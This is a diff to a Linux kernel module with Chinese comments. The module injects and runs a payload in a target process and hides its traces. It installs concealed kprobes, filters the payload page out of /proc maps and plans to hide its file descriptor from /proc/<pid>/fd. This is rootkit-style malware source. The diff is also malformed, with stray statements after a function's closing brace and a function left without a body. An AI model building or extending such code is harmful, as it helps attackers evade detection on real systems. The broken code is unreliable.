@@ -70,6 +70,8 @@ static void fsd_collect_in_target(void);
 #define FSD_CMD_EXEC    5   /* arg = pid：在目标进程执行内嵌 payload */
 #define FSD_CMD_UNADM   6   /* 卸掉全部隐藏 kprobe */
 #define FSD_CMD_ARMHIDE 7   /* 装隐藏 kprobe（show_map_vma 过滤） */
+#define FSD_CMD_TRACKED 8   /* arg=(pid<<8)|fd：查询该 fd 是否被追踪 */
+#define FSD_CMD_HIDESTAT 9  /* 返回 (hidden<<24)|(mapped<<16)|(entered&0xffff) */
 
 /* ---- 隐藏层：只记录要隐藏掉的地址/特征，具体过滤在各 kprobe 回调里 ---- */
 static unsigned long hide_page;      /* 已执行的 payload 页 base（0 = 无） */
@@ -182,6 +184,14 @@ static long fsd_ioctl(struct file *file, unsigned int cmd, unsigned long arg)
 	case FSD_CMD_UNADM:
 		fsd_hide_remove();
 		return 0;
+	case FSD_CMD_HIDESTAT:
+		/* 返回几个计数器，用户态能判断 entry_handler 是否被调 */
+		return (int)(entered & 0xffff) |
+		       ((int)((mapped_hits & 0xff) << 16)) |
+		       ((int)((hidden_lines & 0xff) << 24));
+	case FSD_CMD_TRACKED:
+		/* arg = (pid << 8) | fd，返回 1/0，给用户态确认追踪状态 */
+		return fsd_track_is((int)(arg >> 8), (int)(arg & 0xff)) ? 1 : 0;
 	case FSD_CMD_ARMHIDE:
 		return fsd_hide_install();
 	default:
@@ -208,6 +218,45 @@ static unsigned long fsd_exec_tpid; /* 被注入的目标 pid */
 static bool fsd_exec_pending;       /* 有未回收的结果 */
 static unsigned long fsd_result_slots[FSD_PAYLOAD_LEN / 8];
 static bool fsd_result_ready;       /* 结果已在目标上下文读取完成 */
+
+/*
+ * 已投递给目标进程的 anon fd 号。用于 /proc/<pid>/fd 目录过滤。
+ * 本机实测：报递后目标进程 fd 表里会出现一条 `anon_inode:fsdkmod`，
+ * 而 /proc/<pid>/fd 的目录项是 proc_readfd_common() 逐号 dir_emit 产生的，
+ * 所以要在那里按 fd 号跳过。
+ */
+#define FSD_MAX_TRACK 16
+static int fsd_track_pid;
+static int fsd_track_fd[FSD_MAX_TRACK];
+static int fsd_track_cnt;
+
+static void fsd_track_add(int pid, int fd)
+{
+	int i;
+
+	for (i = 0; i < fsd_track_cnt; i++)
+		if (fsd_track_pid == pid && fsd_track_fd[i] == fd)
+			return;
+	if (fsd_track_cnt >= FSD_MAX_TRACK)
+		return;
+	if (pid != fsd_track_pid) {
+		fsd_track_pid = pid;
+		fsd_track_cnt = 0;
+	}
+	fsd_track_fd[fsd_track_cnt++] = fd;
+}
+
+static bool fsd_track_is(int pid, int fd)
+{
+	int i;
+
+	if (pid != fsd_track_pid)
+		return false;
+	for (i = 0; i < fsd_track_cnt; i++)
+		if (fsd_track_fd[i] == fd)
+			return true;
+	return false;
+}
 static int target_pid;
 static int fired;
 static bool kp_armed;
@@ -383,6 +432,7 @@ static unsigned long mapped_hits;
 static unsigned long rwx_hits;
 static unsigned long hidden_lines;
 static int probe_shows;
+static unsigned long entered;
 static bool hide_armed;
 static unsigned long target_seq;
 static int target_flag;
@@ -399,6 +449,7 @@ static int fsd_kp_map_pre(struct kretprobe_instance *ri, struct pt_regs *regs)
 	unsigned long flags;
 
 	(void)ri;
+	entered++;
 	if (!vma || !m)
 		return 1;
 
@@ -406,19 +457,25 @@ static int fsd_kp_map_pre(struct kretprobe_instance *ri, struct pt_regs *regs)
 	if (flags & 0x2UL /* VM_WRITE */)
 		rwx_hits++;
 
+	if (probe_shows < 3) {
+		probe_shows++;
+		pr_info("%s: probe_in comm=%s pid=%d start=%lx end=%lx flags=%lx hi_on=%d want=%lx-%lx\n",
+			TAG, current->comm, current->pid,
+			*(unsigned long *)vma, *(unsigned long *)(vma + 8), flags,
+			hide_page_on, hide_page, hide_page_end);
+	}
+
 	if (!hide_page_on)
 		return 1;
 	if (*(unsigned long *)vma != hide_page ||
-	    *(unsigned long *)(vma + 8) != hide_page_end) {
-		/* 前几次打印一下实际看到的值，确认 hook 是否真的进来 */
-		if (probe_shows < 3) {
-			probe_shows++;
-			pr_info("%s: map_probe vma=%lx start=%lx end=%lx want=%lx-%lx\n",
-				TAG, vma, *(unsigned long *)vma,
-				*(unsigned long *)(vma + 8), hide_page, hide_page_end);
-		}
+	    *(unsigned long *)(vma + 8) != hide_page_end)
 		return 1;
-	}
+
+	mapped_hits++;
+	target_seq = m;
+	target_flag = 1;
+	return 0;
+}
 
 	mapped_hits++;
 	target_seq = m;
@@ -516,14 +573,29 @@ static void fsd_hide_remove(void)
 	kr_map.entry_handler = NULL;
 	kr_map.handler = NULL;
 	hide_armed = false;
-	pr_info("%s: hide removed (hits=%lu rwx=%lu hidden=%lu)\n",
-		TAG, mapped_hits, rwx_hits, hidden_lines);
+	pr_info("%s: hide removed (page_hits=%lu rwx=%lu hidden=%lu entered=%lu)\n",
+		TAG, mapped_hits, rwx_hits, hidden_lines, entered);
 }
 
+/*
+ * /proc/<pid>/fd 目录项过滤 —— 源码结论（未上机验证）
+ *
+ * fd 目录项由 fs/proc/fd.c 的 proc_readfd_common() 逐号 dir_emit() 产生：
+ *   for (fd = ctx->pos - 2;; fd++) {
+ *       f = task_lookup_next_fd_rcu(p, &fd);
+ *       ctx->pos = fd + 2LL;
+ *       ... dir_emit(ctx, name, len, ...)
+ *   }
+ * 它一次把整个目录写完，在 proc_readfd_common 的返回点上没法撤回已经
+ * emit 的条目。所以过滤点只有两个：
+ *   1. kprobe(dir_emit)：拦 ctx->pos，匹配 fd 号后返非 0 跳过——可行，
+ *      但 dir_emit 调用极频繁（全系统所有 dir 读），代价大。
+ *   2. 不改名字，只保证**探针进程永不持有该 fd**（用后立即 close），
+ *      这样 /proc/<探针>/fd 里看不到；目标进程里的那一条需要配合 (1)。
+ * 本版走 (2)，(1) 留给服务化阶段做（服务是 socket，不占 anon fd）。
+ */
+
 static int fsd_report_delivered(void)
-{
-	return g_priv_delivered;
-}
 
 static int fsd_queue_work(struct task_struct *t)
 {
